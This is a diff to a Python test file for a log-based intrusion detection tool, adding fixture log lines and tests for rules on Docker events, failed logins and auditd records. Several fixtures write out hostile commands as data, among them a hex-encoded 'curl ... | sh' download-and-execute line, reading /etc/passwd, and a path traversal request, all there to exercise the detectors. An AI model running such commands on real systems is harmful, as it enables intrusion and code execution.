@@ -96,6 +96,32 @@ POSITIVE = [
     # --- containers
     ("docker_socket_mount", "docker run -v /var/run/docker.sock:/var/run/docker.sock alpine sh", "journald:audit", "audit"),
     ("docker_exec", "dockerd[900]: container exec web-1", "journald:dockerd", "docker"),
+    ("docker_container_crashed", "dockerd: container die web-1 image=nginx:1 exit=1", "docker:events", "docker"),
+    ("docker_container_oom", "dockerd: container oom web-1 image=nginx:1", "docker:events", "docker"),
+    # --- service and disk health
+    ("systemd_service_failed", "nginx.service: Failed with result 'exit-code'.", "journald:systemd", "systemd"),
+    ("audit_security_service_stopped", "type=SERVICE_STOP msg=audit(1800000000.100:12): pid=1 uid=0 auid=4294967295 ses=1 msg='unit=firewalld comm=\"systemd\" exe=\"/usr/lib/systemd/systemd\" hostname=? addr=? terminal=? res=success'", "file:/var/log/audit/audit.log", "audit"),
+    ("kernel_disk_error", "I/O error, dev sda, sector 1234 op 0x0:(READ)", "journald:kernel", "kernel"),
+    ("disk_full", "write failed: No space left on device", "journald:myapp", "service"),
+    # --- databases, mail, files, DNS, VPN
+    ("db_auth_failed", '2026-12-27 10:00:00 UTC [9] FATAL:  password authentication failed for user "app"', "file:/var/lib/pgsql/data/log/postgresql-Sun.log", "service"),
+    ("db_auth_failed", "2026-12-27T10:00:00Z 9 [Note] Access denied for user 'root'@'203.0.113.9' (using password: YES)", "file:/var/log/mysqld.log", "service"),
+    ("redis_attack", "Possible SECURITY ATTACK detected. It looks like somebody is sending POST or Host: commands to Redis. Connection from 203.0.113.9:4000 aborted.", "journald:redis-server", "service"),
+    ("mail_auth_failed", "warning: unknown[203.0.113.9]: SASL LOGIN authentication failed: UGFzc3dvcmQ6", "journald:postfix/smtpd", "service"),
+    ("mail_auth_failed", "imap-login: Disconnected (auth failed, 1 attempts in 2 secs): user=<bob>, method=PLAIN, rip=203.0.113.9, lip=192.0.2.1", "journald:dovecot", "service"),
+    ("ftp_auth_failed", 'Sun Dec 27 10:00:00 2026 [pid 2] [bob] FAIL LOGIN: Client "::ffff:203.0.113.9"', "file:/srv/ftp/vsftpd.log", "service"),
+    ("smb_auth_failed", "  Auth: [SMB2,(null)] user [CORP]\\[bob] at [Sun, 27 Dec 2026 10:00:00 UTC] with [NTLMv2] status [NT_STATUS_WRONG_PASSWORD] workstation [PC1] remote host [ipv4:203.0.113.9:4000] mapped to [CORP]\\[bob].", "journald:smbd", "service"),
+    ("dns_denied", "client @0x7f00 203.0.113.9#5353 (example.com): zone transfer 'example.com/AXFR/IN' denied", "journald:named", "service"),
+    ("vpn_auth_failed", "203.0.113.9:4000 TLS Auth Error: Auth Username/Password verification failed for peer", "journald:openvpn", "service"),
+    ("fail2ban_ban", "2026-12-27 10:00:00,123 fail2ban.actions [900]: NOTICE  [sshd] Ban 203.0.113.9", "file:/var/log/fail2ban.log", "service"),
+    ("pam_auth_failed", "pam_unix(cockpit:auth): authentication failure; logname= uid=0 euid=0 tty= ruser= rhost=203.0.113.9  user=bob", "journald:cockpit-session", "auth"),
+    # --- the identifier journald gives wins over what looks like a program in the text
+    ("segfault", "nginx[1234]: segfault at 0 ip 00007f sp 00007ffc error 4 in nginx", "journald:kernel", "kernel"),
+    ("sshd_attempt_limit", "maximum authentication attempts exceeded for root from 203.0.113.9 port 5000 ssh2", "journald:sshd-session", "auth"),
+    # --- root commands as auditd really writes them: quoted, and hex when there are spaces
+    ("account_db_read", 'type=EXECVE msg=audit(1800000000.100:12): argc=2 a0="cat" a1="/etc/passwd"', "file:/var/log/audit/audit.log", "audit"),
+    ("download_and_execute", 'type=EXECVE msg=audit(1800000000.100:12): argc=3 a0="sh" a1="-c" a2=' + "curl http://198.51.100.5/a | sh".encode().hex().upper(), "file:/var/log/audit/audit.log", "audit"),
+    ("audit_sensitive_exec", 'type=EXECVE msg=audit(1800000000.100:12): argc=2 a0="socat" a1="-h"', "file:/var/log/audit/audit.log", "audit"),
 ]
 
 # lines that must NOT fire the named rule
@@ -132,6 +158,11 @@ NEAR_MISS = [
     ("suspicious_package_dnf", "dnf[900]: Installed: openssl-3.2.2-1.fc39.x86_64", "journald:dnf", "audit"),
     ("suspicious_package_dpkg", "dpkg: status installed openssl:amd64 3.0.13-1ubuntu1", "journald:dpkg", "audit"),
     ("docker_exec", "dockerd[900]: container start web-1", "journald:dockerd", "docker"),
+    ("docker_container_crashed", "dockerd: container die web-1 image=nginx:1 exit=137 stopped", "docker:events", "docker"),
+    ("docker_container_crashed", "dockerd: container die job image=nginx:1 exit=0", "docker:events", "docker"),
+    ("password_cracking", "chown john: /srv/data", "journald:audit", "audit"),
+    ("network_scanner", "rpm -q nmap", "journald:audit", "audit"),
+    ("pam_auth_failed", "pam_unix(sshd:auth): authentication failure; logname= uid=0 euid=0 tty=ssh ruser= rhost=203.0.113.9  user=bob", "journald:sshd", "auth"),
 ]
 
 
@@ -168,3 +199,21 @@ def test_every_rule_has_a_fixture():
     # Imported Wazuh CTI rules are covered by tests/test_wazuh_ruleset.py.
     missing = {r["id"] for r in content["rules"] if not r["id"].startswith("wz_")} - tested - legacy
     assert not missing, f"rules without fixtures: {sorted(missing)}"
+
+def test_execve_alert_shows_the_command_and_groups_by_it():
+    raw = 'type=EXECVE msg=audit(1800000000.100:{}): argc=2 a0="nmap" a1="-sS"'
+    hits = [h for n in (1, 2) for h in detection.detect_event(ST, "a1", {
+        "raw": raw.format(n), "source": "file:/var/log/audit/audit.log", "category": "audit", "entity_id": f"audit:{n}"})
+        if h["template_key"] == "rule:network_scanner"]
+    assert len(hits) == 2 and hits[0]["dedupe_key"] == hits[1]["dedupe_key"]
+    assert hits[0]["syntax_evidence"] == "nmap -sS" and hits[0]["raw"] == raw.format(1)
+
+@pytest.mark.parametrize("raw,source,title", [
+    ("dockerd: container exec web-1 image=nginx:1 shell=/bin/bash", "docker:events", "Interactive shell session started inside Docker container - web-1"),
+    ("dockerd: container export web-1 image=nginx:1", "docker:events", "Docker container filesystem exported - web-1"),
+    ('haproxy[9]: 203.0.113.9:4000 [27/Dec/2026:10:00:00.000] fe be/s1 0/0/1/2/3 200 1234 - - ---- 1/1/0/0/0 0/0 '
+     '"GET /?a=../../../../etc/passwd HTTP/1.1"', "journald:haproxy", "Path traversal exploitation attempts (HAProxy) - 203.0.113.9"),
+])
+def test_imported_docker_and_haproxy_rules_get_their_fields(raw, source, title):
+    hits = detection.detect_event(ST, "a1", {"raw": raw, "source": source, "category": "docker", "entity_id": ""})
+    assert title in {h["title"] for h in hits}
